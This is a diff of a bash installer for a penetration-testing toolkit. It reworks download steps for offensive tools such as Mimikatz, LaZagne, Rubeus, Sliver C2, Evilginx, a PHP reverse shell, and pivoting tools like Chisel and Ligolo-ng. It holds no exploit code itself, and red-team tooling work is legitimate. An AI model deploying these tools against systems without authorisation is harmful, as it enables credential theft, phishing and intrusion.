     echo 'export PATH=$PATH:$HOME/go/bin' >> "$HOME/.zshrc"
     info "Added \$HOME/go/bin to PATH in ~/.zshrc — restart your shell or 'source ~/.zshrc'"
@@ -1091,7 +1170,7 @@ install_sharphound() {
   is_installed_file "$TOOLS_DIR/windows-bins/SharpHound.zip" && { skip "SharpHound"; return 0; }
   ensure_dir "$TOOLS_DIR/windows-bins"
   dry_or_run "Downloading SharpHound" bash -c \
-    "wget -q -O '$TOOLS_DIR/windows-bins/SharpHound.zip' https://github.com/SpecterOps/SharpHound/releases/latest/download/SharpHound.zip"
+    "u=\$(rf_gh_asset SpecterOps/SharpHound 'SharpHound_v[0-9.]*_windows_x86\\.zip') && [ -n \"\$u\" ] && rf_dl \"\$u\" '$TOOLS_DIR/windows-bins/SharpHound.zip'" || return 1
   info "Windows tool — copy SharpHound.exe/.ps1 from the zip to your target/relay Windows host."
 }
 
@@ -1102,7 +1181,7 @@ install_rubeus() {
   is_installed_file "$TOOLS_DIR/Rubeus/.git" && { skip "Rubeus"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Rubeus" git clone --quiet https://github.com/GhostPack/Rubeus "$TOOLS_DIR/Rubeus"
+  dry_or_run "Cloning Rubeus" rf_clone --quiet https://github.com/GhostPack/Rubeus "$TOOLS_DIR/Rubeus" || return 1
   info "GhostPack ships source only (by design, to avoid stale AV signatures on prebuilt binaries)."
   info "Build with Visual Studio or 'msbuild Rubeus.sln' on a Windows dev box, then transfer the compiled .exe."
 }
@@ -1114,7 +1193,7 @@ install_group3r() {
   is_installed_file "$TOOLS_DIR/windows-bins/Group3r.exe" && { skip "Group3r"; return 0; }
   ensure_dir "$TOOLS_DIR/windows-bins"
   dry_or_run "Downloading Group3r.exe" bash -c \
-    "wget -q -O '$TOOLS_DIR/windows-bins/Group3r.exe' https://github.com/Group3r/Group3r/releases/latest/download/Group3r.exe"
+    "rf_wget -q -O '$TOOLS_DIR/windows-bins/Group3r.exe' https://github.com/Group3r/Group3r/releases/latest/download/Group3r.exe" || return 1
   info "Windows tool — run from a domain-joined host, e.g. Group3r.exe -f out.log"
 }
 
@@ -1125,7 +1204,7 @@ install_adrecon() {
   is_installed_file "$TOOLS_DIR/ADRecon/.git" && { skip "ADRecon"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning ADRecon" git clone --quiet https://github.com/adrecon/ADRecon "$TOOLS_DIR/ADRecon"
+  dry_or_run "Cloning ADRecon" rf_clone --quiet https://github.com/adrecon/ADRecon "$TOOLS_DIR/ADRecon" || return 1
   info "Windows tool — copy ADRecon.ps1 to a domain-joined host and run it there."
 }
 
@@ -1138,7 +1217,7 @@ install_adpathfinder() {
   is_installed_file "$TOOLS_DIR/AD-PathFinder/.venv" && { skip "AD-PathFinder"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning AD-PathFinder" git clone --quiet https://github.com/NetSPI/AD-PathFinder.git "$TOOLS_DIR/AD-PathFinder"
+  dry_or_run "Cloning AD-PathFinder" rf_clone --quiet https://github.com/NetSPI/AD-PathFinder.git "$TOOLS_DIR/AD-PathFinder" || return 1
   ensure_py_venv
   dry_or_run "Creating venv for AD-PathFinder" python3 -m venv "$TOOLS_DIR/AD-PathFinder/.venv"
   dry_or_run "Installing AD-PathFinder (editable)" bash -c \
@@ -1153,7 +1232,7 @@ install_prenum() {
   is_installed_file "$TOOLS_DIR/prenum/.git" && { skip "prenum"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning prenum" git clone --quiet https://github.com/4ndr34z/prenum "$TOOLS_DIR/prenum"
+  dry_or_run "Cloning prenum" rf_clone --quiet https://github.com/4ndr34z/prenum "$TOOLS_DIR/prenum" || return 1
   info "Windows tool — build/transfer to a Windows host on the target network."
 }
 
@@ -1164,7 +1243,7 @@ install_invoke_pre2kspray() {
   is_installed_file "$TOOLS_DIR/windows-scripts/Pre2kSpray.ps1" && { skip "Invoke-Pre2kSpray"; return 0; }
   ensure_dir "$TOOLS_DIR/windows-scripts"
   dry_or_run "Downloading Pre2kSpray.ps1" bash -c \
-    "wget -q -O '$TOOLS_DIR/windows-scripts/Pre2kSpray.ps1' https://raw.githubusercontent.com/eversinc33/Invoke-Pre2kSpray/main/Pre2kSpray.ps1"
+    "rf_wget -q -O '$TOOLS_DIR/windows-scripts/Pre2kSpray.ps1' https://raw.githubusercontent.com/eversinc33/Invoke-Pre2kSpray/main/Pre2kSpray.ps1" || return 1
 }
 
 TOOL_NAME[adexplorersnapshot]="ADExplorerSnapshot.py"
@@ -1174,7 +1253,7 @@ install_adexplorersnapshot() {
   is_installed_pipx adexplorersnapshot && { skip "ADExplorerSnapshot.py"; return 0; }
   is_installed_cmd adexplorersnapshot && { skip "ADExplorerSnapshot.py"; return 0; }
   check_tool pipx pipx
-  dry_or_run "Installing ADExplorerSnapshot.py via pipx" pipx install git+https://github.com/c3c/ADExplorerSnapshot.py.git
+  dry_or_run "Installing ADExplorerSnapshot.py via pipx" pipx install "$(rf_git_spec https://github.com/c3c/ADExplorerSnapshot.py.git)"
 }
 
 TOOL_NAME[timeroast]="Timeroast"
@@ -1184,7 +1263,7 @@ install_timeroast() {
   is_installed_file "$TOOLS_DIR/Timeroast/timeroast.py" && { skip "Timeroast"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Timeroast" git clone --quiet https://github.com/SecuraBV/Timeroast "$TOOLS_DIR/Timeroast"
+  dry_or_run "Cloning Timeroast" rf_clone --quiet https://github.com/SecuraBV/Timeroast "$TOOLS_DIR/Timeroast" || return 1
   info "Linux tool — run: sudo python3 $TOOLS_DIR/Timeroast/timeroast.py <DC-IP>"
 }
 
@@ -1196,9 +1275,11 @@ install_rusthound() {
     skip "RustHound-CE"
     return 0
   fi
+  arch_need "RustHound-CE" "build it: cargo install rusthound-ce" amd64 arm64 || return 0
+  local rh_arch="x86_64"; [ "$ARCH_DEB" = arm64 ] && rh_arch="arm64"
   ensure_dir "$TOOLS_DIR/rusthound-ce"
-  dry_or_run "Downloading RustHound-CE (Linux x86_64)" bash -c \
-    "wget -q -O '$TOOLS_DIR/rusthound-ce/rusthound-ce-linux.tar.gz' https://github.com/g0h4n/RustHound-CE/releases/latest/download/rusthound-ce-Linux-gnu-x86_64.tar.gz"
+  dry_or_run "Downloading RustHound-CE (Linux $rh_arch)" bash -c \
+    "rf_wget -q -O '$TOOLS_DIR/rusthound-ce/rusthound-ce-linux.tar.gz' https://github.com/g0h4n/RustHound-CE/releases/latest/download/rusthound-ce-Linux-gnu-${rh_arch}.tar.gz" || return 1
   dry_or_run "Extracting RustHound-CE" bash -c \
     "tar -xzf '$TOOLS_DIR/rusthound-ce/rusthound-ce-linux.tar.gz' -C '$TOOLS_DIR/rusthound-ce' && chmod +x '$TOOLS_DIR/rusthound-ce/rusthound-ce' 2>/dev/null || true"
   info "Linux collector — run: $TOOLS_DIR/rusthound-ce/rusthound-ce -d <domain> -u <user> -p <pass> -c All --zip"
@@ -1211,7 +1292,7 @@ install_soaphound() {
   is_installed_file "$TOOLS_DIR/SOAPHound/.git" && { skip "SOAPHound"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning SOAPHound" git clone --quiet https://github.com/FalconForceTeam/SOAPHound "$TOOLS_DIR/SOAPHound"
+  dry_or_run "Cloning SOAPHound" rf_clone --quiet https://github.com/FalconForceTeam/SOAPHound "$TOOLS_DIR/SOAPHound" || return 1
   info "Source only — build with 'dotnet build -c Release', then transfer SOAPHound.exe to a domain host."
 }
 
@@ -1224,7 +1305,7 @@ install_soapy() {
   is_installed_cmd SOAPy && { skip "SOAPy"; return 0; }
   is_installed_pipx SOAPy && { skip "SOAPy"; return 0; }
   check_tool pipx pipx
-  dry_or_run "Installing SOAPy via pipx" pipx install git+https://github.com/logangoins/SOAPy
+  dry_or_run "Installing SOAPy via pipx" pipx install "$(rf_git_spec https://github.com/logangoins/SOAPy)"
   info "Run 'SOAPy -h' to get started (needs a SOCKS5 proxy to the target's ADWS)."
 }
 
@@ -1237,7 +1318,7 @@ install_adwsdomaindump() {
   check_tool git git
   check_tool pipx pipx
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning adwsdomaindump" git clone --quiet https://github.com/mverschu/adwsdomaindump "$TOOLS_DIR/adwsdomaindump"
+  dry_or_run "Cloning adwsdomaindump" rf_clone --quiet https://github.com/mverschu/adwsdomaindump "$TOOLS_DIR/adwsdomaindump" || return 1
   dry_or_run "Installing adwsdomaindump via pipx" bash -c "cd '$TOOLS_DIR/adwsdomaindump' && pipx install ."
   info "Run 'adwsdomaindump -h' to get started."
 }
@@ -1245,12 +1326,12 @@ install_adwsdomaindump() {
 # ── Command & Control / Shells ────────────────────────────────
 TOOL_NAME[penelope]="Penelope"
 TOOL_DESC[penelope]="Modern netcat replacement / shell handler for RCE post-exploitation — auto-upgrades shells, logging, more."
-TOOL_CHECK[penelope]="pipx:penelope cmd:penelope"
+TOOL_CHECK[penelope]="pipx:penelope-shell-handler cmd:penelope"
 install_penelope() {
-  is_installed_pipx penelope && { skip "Penelope"; return 0; }
+  is_installed_pipx penelope-shell-handler && { skip "Penelope"; return 0; }
   is_installed_cmd penelope && { skip "Penelope"; return 0; }
   check_tool pipx pipx
-  dry_or_run "Installing Penelope via pipx" pipx install git+https://github.com/brightio/penelope
+  dry_or_run "Installing Penelope via pipx" pipx install "$(rf_git_spec https://github.com/brightio/penelope)"
 }
 
 TOOL_NAME[sliver]="Sliver C2"
@@ -1258,8 +1339,19 @@ TOOL_DESC[sliver]="Full-featured, open-source C2 framework (Cobalt Strike-style 
 TOOL_CHECK[sliver]="cmd:sliver-server"
 install_sliver() {
   is_installed_cmd sliver-server && { skip "Sliver C2"; return 0; }
-  check_tool curl curl
-  dry_or_run "Installing Sliver C2" bash -c "curl -fsSL https://sliver.sh/install | sudo bash"
+  if apt_available sliver; then
+    apt_install sliver || return 1
+  else
+    check_tool curl curl
+    local script
+    if [ "$DRY_RUN" = true ]; then
+      echo -e "${DIM}[dry-run]${NC} 'sliver' isn't in this distro's apt repos — would download https://sliver.sh/install, show its sha256 and ask before running it as root (--allow-unverified skips the question)"
+    else
+      script="$(rf_remote_script https://sliver.sh/install)" || return 1
+      dry_or_run "Installing Sliver C2 (vendor script)" sudo bash "$script"; local rc=$?
+      rm -f "$script"; [ $rc -eq 0 ] || return $rc
+    fi
+  fi
   dry_or_run "Enabling Sliver service" sudo systemctl enable sliver
   apt_install mingw-w64 "https://www.mingw-w64.org/ (needed for Windows payload builds)"
 }
@@ -1279,7 +1371,7 @@ install_php_reverse_shell() {
   is_installed_file "$TOOLS_DIR/shells/php_reverse_shell.php" && { skip "PHP Reverse Shell"; return 0; }
   ensure_dir "$TOOLS_DIR/shells"
   dry_or_run "Downloading php_reverse_shell.php" bash -c \
-    "wget -q -O '$TOOLS_DIR/shells/php_reverse_shell.php' https://raw.githubusercontent.com/ivan-sincek/php-reverse-shell/refs/heads/master/src/reverse/php_reverse_shell.php"
+    "rf_wget -q -O '$TOOLS_DIR/shells/php_reverse_shell.php' https://raw.githubusercontent.com/ivan-sincek/php-reverse-shell/refs/heads/master/src/reverse/php_reverse_shell.php" || return 1
 }
 
 TOOL_NAME[netcat64]="Netcat64 (Windows)"
@@ -1289,7 +1381,7 @@ install_netcat64() {
   is_installed_file "$TOOLS_DIR/windows-bins/nc64.exe" && { skip "Netcat64"; return 0; }
   ensure_dir "$TOOLS_DIR/windows-bins"
   dry_or_run "Downloading nc64.exe" bash -c \
-    "wget -q -O '$TOOLS_DIR/windows-bins/nc64.exe' https://github.com/int0x33/nc.exe/raw/refs/heads/master/nc64.exe"
+    "rf_wget -q -O '$TOOLS_DIR/windows-bins/nc64.exe' https://github.com/int0x33/nc.exe/raw/refs/heads/master/nc64.exe" || return 1
 }
 
 TOOL_NAME[chisel]="Chisel"
@@ -1297,18 +1389,19 @@ TOOL_DESC[chisel]="Single-binary fast TCP/UDP tunneling over HTTP — pairs with
 TOOL_CHECK[chisel]="file:$TOOLS_DIR/chisel"
 install_chisel() {
   is_installed_file "$TOOLS_DIR/chisel" && { skip "Chisel"; return 0; }
+  arch_need "Chisel" "go install github.com/jpillora/chisel@latest" amd64 arm64 || return 0
   ensure_dir "$TOOLS_DIR"
   if [ "$DRY_RUN" = true ]; then
-    echo -e "${DIM}[dry-run]${NC} would resolve the latest Chisel release from the GitHub API and download+extract its linux_amd64 binary"
+    echo -e "${DIM}[dry-run]${NC} would resolve the latest Chisel release from the GitHub API and download+extract its linux_${ARCH_DEB} binary"
   else
     check_tool curl curl
     local url
-    url="$(curl -fsSL https://api.github.com/repos/jpillora/chisel/releases/latest | grep -Po '"browser_download_url":\s*"\K[^"]*linux_amd64\.gz' | head -1)"
+    url="$(rf_gh_asset jpillora/chisel "linux_${ARCH_DEB}\\.gz")"
     if [ -z "$url" ]; then
-      error "Couldn't resolve the latest Chisel linux_amd64 release asset from the GitHub API — check network/rate limits and try again."
+      error "Couldn't resolve the latest Chisel linux_${ARCH_DEB} release asset from the GitHub API — check network/rate limits and try again."
       return 1
     fi
-    run_step "Downloading Chisel" wget -q -O "$TOOLS_DIR/chisel.gz" "$url"
+    run_step "Downloading Chisel" rf_wget -q -O "$TOOLS_DIR/chisel.gz" "$url" || return 1
     run_step "Extracting Chisel" gunzip -f "$TOOLS_DIR/chisel.gz"
     run_step "Making chisel executable" chmod +x "$TOOLS_DIR/chisel"
   fi
@@ -1323,7 +1416,7 @@ install_donut() {
   check_tool git git
   check_tool make make
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Donut" git clone --quiet https://github.com/TheWover/donut.git "$TOOLS_DIR/donut"
+  dry_or_run "Cloning Donut" rf_clone --quiet https://github.com/TheWover/donut.git "$TOOLS_DIR/donut" || return 1
   dry_or_run "Building Donut" bash -c "cd '$TOOLS_DIR/donut' && make"
   info "Binary at $TOOLS_DIR/donut/donut"
 }
@@ -1336,7 +1429,7 @@ install_evilginx() {
   check_tool git git
   check_tool go golang-go
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Evilginx" git clone --quiet https://github.com/kgretzky/evilginx2.git "$TOOLS_DIR/evilginx2"
+  dry_or_run "Cloning Evilginx" rf_clone --quiet https://github.com/kgretzky/evilginx2.git "$TOOLS_DIR/evilginx2" || return 1
   dry_or_run "Building Evilginx" bash -c "cd '$TOOLS_DIR/evilginx2' && make"
   info "Binary + phishlets/redirectors at $TOOLS_DIR/evilginx2/build — run 'sudo ./evilginx' from that directory."
 }
@@ -1344,27 +1437,27 @@ install_evilginx() {
 # ── Pivoting & Tunneling ───────────────────────────────────────
 TOOL_NAME[ligolo_ng]="Ligolo-ng"
 TOOL_DESC[ligolo_ng]="Tunneling/pivoting tool using TUN interfaces — reach internal networks through a compromised host."
-TOOL_CHECK[ligolo_ng]="file:$TOOLS_DIR/ligolo-ng/ligolo-ng_proxy_linux_amd64.tar.gz"
+TOOL_CHECK[ligolo_ng]="file:$TOOLS_DIR/ligolo-ng/ligolo-ng_proxy_linux_${ARCH_DEB}.tar.gz"
 install_ligolo_ng() {
-  is_installed_file "$TOOLS_DIR/ligolo-ng/ligolo-ng_proxy_linux_amd64.tar.gz" && { skip "Ligolo-ng"; return 0; }
+  is_installed_file "$TOOLS_DIR/ligolo-ng/ligolo-ng_proxy_linux_${ARCH_DEB}.tar.gz" && { skip "Ligolo-ng"; return 0; }
+  arch_need "Ligolo-ng" "go install github.com/nicocha30/ligolo-ng/cmd/proxy@latest" amd64 arm64 || return 0
   ensure_dir "$TOOLS_DIR/ligolo-ng"
   if [ "$DRY_RUN" = true ]; then
-    echo -e "${DIM}[dry-run]${NC} would resolve the latest Ligolo-ng release from the GitHub API and download its linux_amd64 proxy tarball + windows_amd64 agent zip"
+    echo -e "${DIM}[dry-run]${NC} would resolve the latest Ligolo-ng release from the GitHub API and download its linux_${ARCH_DEB} proxy tarball + windows_amd64 agent zip"
   else
     check_tool curl curl
     # Resolve the latest release instead of pinning a version that goes
     # stale — one API call, then pull the proxy (Linux) and agent
     # (Windows) amd64 assets out of it.
-    local release_json proxy_url agent_url
-    release_json="$(curl -fsSL https://api.github.com/repos/nicocha30/ligolo-ng/releases/latest)"
-    proxy_url="$(printf '%s' "$release_json" | grep -Po '"browser_download_url":\s*"\K[^"]*proxy_[^"]*_linux_amd64\.tar\.gz' | head -1)"
-    agent_url="$(printf '%s' "$release_json" | grep -Po '"browser_download_url":\s*"\K[^"]*agent_[^"]*_windows_amd64\.zip' | head -1)"
+    local proxy_url agent_url
+    proxy_url="$(rf_gh_asset nicocha30/ligolo-ng "proxy_[^\"]*_linux_${ARCH_DEB}\\.tar\\.gz")"
+    agent_url="$(rf_gh_asset nicocha30/ligolo-ng 'agent_[^"]*_windows_amd64\.zip')"
     if [ -z "$proxy_url" ] || [ -z "$agent_url" ]; then
       error "Couldn't resolve the latest Ligolo-ng release assets from the GitHub API — check network/rate limits and try again."
       return 1
     fi
-    run_step "Downloading ligolo-ng proxy (Linux)" wget -q -O "$TOOLS_DIR/ligolo-ng/ligolo-ng_proxy_linux_amd64.tar.gz" "$proxy_url"
-    run_step "Downloading ligolo-ng agent (Windows)" wget -q -O "$TOOLS_DIR/ligolo-ng/ligolo-ng_agent_windows_amd64.zip" "$agent_url"
+    run_step "Downloading ligolo-ng proxy (Linux)" rf_wget -q -O "$TOOLS_DIR/ligolo-ng/ligolo-ng_proxy_linux_${ARCH_DEB}.tar.gz" "$proxy_url" || return 1
+    run_step "Downloading ligolo-ng agent (Windows)" rf_wget -q -O "$TOOLS_DIR/ligolo-ng/ligolo-ng_agent_windows_amd64.zip" "$agent_url" || return 1
   fi
   info "Extract the proxy tarball locally; drop the agent zip's .exe on the target."
 }
@@ -1386,7 +1479,7 @@ install_naabu() {
   fi
   check_tool go golang-go
   apt_install libpcap-dev "the libpcap development headers (naabu won't build without them)"
-  dry_or_run "Installing naabu via go install" go install -v github.com/projectdiscovery/naabu/v2/cmd/naabu@latest
+  dry_or_run "Installing naabu via go install" go install -v "$(rf_go_spec github.com/projectdiscovery/naabu/v2/cmd/naabu)"
   if ! grep -q 'HOME/go/bin' "$HOME/.zshrc" 2>/dev/null; then
     echo 'export PATH=$PATH:$HOME/go/bin' >> "$HOME/.zshrc"
     info "Added \$HOME/go/bin to PATH in ~/.zshrc — restart your shell or 'source ~/.zshrc'"
@@ -1416,7 +1509,7 @@ install_smb_killer() {
   is_installed_file "$TOOLS_DIR/SMB_Killer.py" && { skip "SMB_Killer.py"; return 0; }
   ensure_dir "$TOOLS_DIR"
   dry_or_run "Downloading SMB_Killer.py" bash -c \
-    "wget -q -O '$TOOLS_DIR/SMB_Killer.py' https://raw.githubusercontent.com/overgrowncarrot1/SMB_Killer/refs/heads/main/SMB_Killer.py"
+    "rf_wget -q -O '$TOOLS_DIR/SMB_Killer.py' https://raw.githubusercontent.com/overgrowncarrot1/SMB_Killer/refs/heads/main/SMB_Killer.py" || return 1
 }
 
 TOOL_NAME[udpz]="UDPz"
@@ -1427,7 +1520,7 @@ install_udpz() {
   check_tool docker docker.io
   dry_or_run "Starting Docker service" sudo systemctl enable --now docker
   ensure_dir "$TOOLS_DIR/udpz"
-  dry_or_run "Cloning UDPz" git clone --quiet https://github.com/FalconOpsLLC/udpz.git "$TOOLS_DIR/udpz"
+  dry_or_run "Cloning UDPz" rf_clone --quiet https://github.com/FalconOpsLLC/udpz.git "$TOOLS_DIR/udpz" || return 1
   dry_or_run "Building UDPz Docker image" bash -c "cd '$TOOLS_DIR/udpz' && sudo docker build --tag=udpz --network=host ."
   dry_or_run "Adding user to docker group" sudo usermod -aG docker "$(whoami)"
 
@@ -1453,14 +1546,6 @@ WRAPPER_EOF
   info "udpz command installed to /usr/local/bin — log out/in for docker group to apply."
 }
 
-TOOL_NAME[nbtscan]="nbtscan"
-TOOL_DESC[nbtscan]="NetBIOS name sweep across a subnet — build a computer-name/MAC list without domain credentials."
-TOOL_CHECK[nbtscan]="apt:nbtscan"
-install_nbtscan() {
-  is_installed_apt nbtscan && { skip "nbtscan"; return 0; }
-  apt_install nbtscan "https://github.com/resurrecting-open-source-projects/nbtscan"
-}
-
 # ── Web & File Transfer ─────────────────────────────────────────
 TOOL_NAME[updog]="Updog"
 TOOL_DESC[updog]="SimpleHTTPServer replacement with upload support, ad hoc SSL, and basic auth — quick file transfer during engagements."
@@ -1479,7 +1564,7 @@ install_mimikatz() {
   is_installed_file "$TOOLS_DIR/windows-bins/mimikatz_trunk.zip" && { skip "Mimikatz"; return 0; }
   ensure_dir "$TOOLS_DIR/windows-bins"
   dry_or_run "Downloading mimikatz" bash -c \
-    "wget -q -O '$TOOLS_DIR/windows-bins/mimikatz_trunk.zip' https://github.com/gentilkiwi/mimikatz/releases/download/2.2.0-20220919/mimikatz_trunk.zip"
+    "rf_wget -q -O '$TOOLS_DIR/windows-bins/mimikatz_trunk.zip' https://github.com/gentilkiwi/mimikatz/releases/download/2.2.0-20220919/mimikatz_trunk.zip" || return 1
 }
 
 TOOL_NAME[lazagne]="LaZagne"
@@ -1489,17 +1574,7 @@ install_lazagne() {
   is_installed_file "$TOOLS_DIR/windows-bins/LaZagne.exe" && { skip "LaZagne"; return 0; }
   ensure_dir "$TOOLS_DIR/windows-bins"
   dry_or_run "Downloading LaZagne.exe" bash -c \
-    "wget -q -O '$TOOLS_DIR/windows-bins/LaZagne.exe' https://github.com/AlessandroZ/LaZagne/releases/download/v2.4.7/LaZagne.exe"
-}
-
-TOOL_NAME[juicypotatong]="JuicyPotatoNG"
-TOOL_DESC[juicypotatong]="Windows privilege escalation via token impersonation (successor to JuicyPotato/RoguePotato)."
-TOOL_CHECK[juicypotatong]="file:$TOOLS_DIR/windows-bins/JuicyPotatoNG.zip"
-install_juicypotatong() {
-  is_installed_file "$TOOLS_DIR/windows-bins/JuicyPotatoNG.zip" && { skip "JuicyPotatoNG"; return 0; }
-  ensure_dir "$TOOLS_DIR/windows-bins"
-  dry_or_run "Downloading JuicyPotatoNG" bash -c \
-    "wget -q -O '$TOOLS_DIR/windows-bins/JuicyPotatoNG.zip' https://github.com/antonioCoco/JuicyPotatoNG/releases/download/v1.1/JuicyPotatoNG.zip"
+    "rf_wget -q -O '$TOOLS_DIR/windows-bins/LaZagne.exe' https://github.com/AlessandroZ/LaZagne/releases/download/v2.4.7/LaZagne.exe" || return 1
 }
 
 TOOL_NAME[sysinternals]="Sysinternals Suite"
@@ -1510,7 +1585,7 @@ install_sysinternals() {
   check_tool unzip unzip
   ensure_dir "$TOOLS_DIR/windows-bins"
   dry_or_run "Downloading Sysinternals Suite" bash -c \
-    "wget -q -O '$TOOLS_DIR/windows-bins/SysinternalsSuite.zip' https://download.sysinternals.com/files/SysinternalsSuite.zip"
+    "rf_wget -q -O '$TOOLS_DIR/windows-bins/SysinternalsSuite.zip' https://download.sysinternals.com/files/SysinternalsSuite.zip" || return 1
   dry_or_run "Extracting Sysinternals Suite" bash -c \
     "unzip -q -o '$TOOLS_DIR/windows-bins/SysinternalsSuite.zip' -d '$TOOLS_DIR/windows-bins/SysinternalsSuite/'"
 }
@@ -1523,7 +1598,7 @@ install_peass_ng() {
   is_installed_file "$TOOLS_DIR/PEASS-ng/.git" && { skip "PEASS-ng (linPEAS/winPEAS)"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning PEASS-ng" git clone --quiet https://github.com/peass-ng/PEASS-ng.git "$TOOLS_DIR/PEASS-ng"
+  dry_or_run "Cloning PEASS-ng" rf_clone --quiet https://github.com/peass-ng/PEASS-ng.git "$TOOLS_DIR/PEASS-ng" || return 1
   info "linPEAS: $TOOLS_DIR/PEASS-ng/linPEAS/linpeas.sh (run directly on a Linux target)"
   info "winPEAS: prebuilt exes under $TOOLS_DIR/PEASS-ng/winPEAS/winPEASexe/binaries/"
 }
@@ -1535,7 +1610,7 @@ install_pspy() {
   is_installed_file "$TOOLS_DIR/pspy64" && { skip "pspy"; return 0; }
   ensure_dir "$TOOLS_DIR"
   dry_or_run "Downloading pspy64" bash -c \
-    "wget -q -O '$TOOLS_DIR/pspy64' https://github.com/DominicBreuker/pspy/releases/latest/download/pspy64 && chmod +x '$TOOLS_DIR/pspy64'"
+    "rf_wget -q -O '$TOOLS_DIR/pspy64' https://github.com/DominicBreuker/pspy/releases/latest/download/pspy64 && chmod +x '$TOOLS_DIR/pspy64'" || return 1
   info "Static binary, no deps — copy $TOOLS_DIR/pspy64 to a Linux target and run it directly."
 }
 
@@ -1546,7 +1621,7 @@ install_linux_exploit_suggester() {
   is_installed_file "$TOOLS_DIR/linux-exploit-suggester/.git" && { skip "linux-exploit-suggester"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning linux-exploit-suggester" git clone --quiet https://github.com/mzet-/linux-exploit-suggester.git "$TOOLS_DIR/linux-exploit-suggester"
+  dry_or_run "Cloning linux-exploit-suggester" rf_clone --quiet https://github.com/mzet-/linux-exploit-suggester.git "$TOOLS_DIR/linux-exploit-suggester" || return 1
   dry_or_run "Making les.sh executable" chmod +x "$TOOLS_DIR/linux-exploit-suggester/les.sh"
   info "Run directly on a Linux target: $TOOLS_DIR/linux-exploit-suggester/les.sh"
 }
@@ -1558,7 +1633,7 @@ install_seatbelt() {
   is_installed_file "$TOOLS_DIR/Seatbelt/.git" && { skip "Seatbelt"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Seatbelt" git clone --quiet https://github.com/GhostPack/Seatbelt "$TOOLS_DIR/Seatbelt"
+  dry_or_run "Cloning Seatbelt" rf_clone --quiet https://github.com/GhostPack/Seatbelt "$TOOLS_DIR/Seatbelt" || return 1
   info "GhostPack ships source only — build with Visual Studio or 'msbuild Seatbelt.sln' on Windows, then transfer the .exe."
 }
 
@@ -1569,7 +1644,7 @@ install_privesccheck() {
   is_installed_file "$TOOLS_DIR/PrivescCheck/.git" && { skip "PrivescCheck"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning PrivescCheck" git clone --quiet https://github.com/itm4n/PrivescCheck.git "$TOOLS_DIR/PrivescCheck"
+  dry_or_run "Cloning PrivescCheck" rf_clone --quiet https://github.com/itm4n/PrivescCheck.git "$TOOLS_DIR/PrivescCheck" || return 1
   info "Windows tool — copy $TOOLS_DIR/PrivescCheck/PrivescCheck.ps1 to your target/relay Windows host."
 }
 
@@ -1584,7 +1659,7 @@ install_sublime_text() {
   # image where the directory doesn't already exist.
   dry_or_run "Creating /etc/apt/keyrings" sudo mkdir -p /etc/apt/keyrings
   dry_or_run "Adding Sublime Text GPG key" bash -c \
-    "wget -qO - https://download.sublimetext.com/sublimehq-pub.gpg | sudo tee /etc/apt/keyrings/sublimehq-pub.asc > /dev/null"
+    "rf_apt_key https://download.sublimetext.com/sublimehq-pub.gpg /etc/apt/keyrings/sublimehq-pub.asc"
   dry_or_run "Adding Sublime Text apt source" bash -c \
     "echo -e 'Types: deb\nURIs: https://download.sublimetext.com/\nSuites: apt/stable/\nSigned-By: /etc/apt/keyrings/sublimehq-pub.asc' | sudo tee /etc/apt/sources.list.d/sublime-text.sources > /dev/null"
   # This 'apt update' is required here specifically because we just
@@ -1614,37 +1689,6 @@ install_system_update() {
 }
 
 # ── OPSEC ─────────────────────────────────────────────────────
-TOOL_NAME[redwarden]="RedWarden"
-TOOL_DESC[redwarden]="Malleable C2 redirector — filters/cloaks traffic in front of a listener (Sliver, etc.) based on request fingerprinting."
-TOOL_CHECK[redwarden]="file:$TOOLS_DIR/RedWarden/venv"
-install_redwarden() {
-  is_installed_file "$TOOLS_DIR/RedWarden/venv" && { skip "RedWarden"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning RedWarden" git clone --quiet https://github.com/mgeeky/RedWarden.git "$TOOLS_DIR/RedWarden"
-  ensure_py_venv
-  dry_or_run "Creating venv for RedWarden" python3 -m venv "$TOOLS_DIR/RedWarden/venv"
-  dry_or_run "Installing RedWarden requirements" bash -c \
-    "'$TOOLS_DIR/RedWarden/venv/bin/pip' install -q -r '$TOOLS_DIR/RedWarden/requirements.txt'"
-  info "Run via: $TOOLS_DIR/RedWarden/venv/bin/python $TOOLS_DIR/RedWarden/redwarden.py -c <config.yaml>"
-}
-
-TOOL_NAME[mangle]="Mangle"
-TOOL_DESC[mangle]="Randomizes PE metadata/signatures on generated payloads (Sliver implants, etc.) to dodge static AV/EDR signatures."
-TOOL_CHECK[mangle]="cmd:Mangle file:$HOME/go/bin/Mangle"
-install_mangle() {
-  if is_installed_cmd Mangle || is_installed_file "$HOME/go/bin/Mangle"; then
-    skip "Mangle"
-    return 0
-  fi
-  check_tool go golang-go
-  dry_or_run "Installing Mangle via go install" go install github.com/optiv/Mangle@latest
-  if ! grep -q 'HOME/go/bin' "$HOME/.zshrc" 2>/dev/null; then
-    echo 'export PATH=$PATH:$HOME/go/bin' >> "$HOME/.zshrc"
-    info "Added \$HOME/go/bin to PATH in ~/.zshrc — restart your shell or 'source ~/.zshrc'"
-  fi
-}
-
 TOOL_NAME[proxychains_ng]="proxychains-ng"
 TOOL_DESC[proxychains_ng]="Force any TCP client through a SOCKS/HTTP proxy chain — routes tools through your pivots/C2 egress."
 TOOL_CHECK[proxychains_ng]="apt:proxychains4"
@@ -1659,11 +1703,12 @@ TOOL_DESC[aws_cli]="Official AWS command-line tool — credentials/session setup
 TOOL_CHECK[aws_cli]="cmd:aws"
 install_aws_cli() {
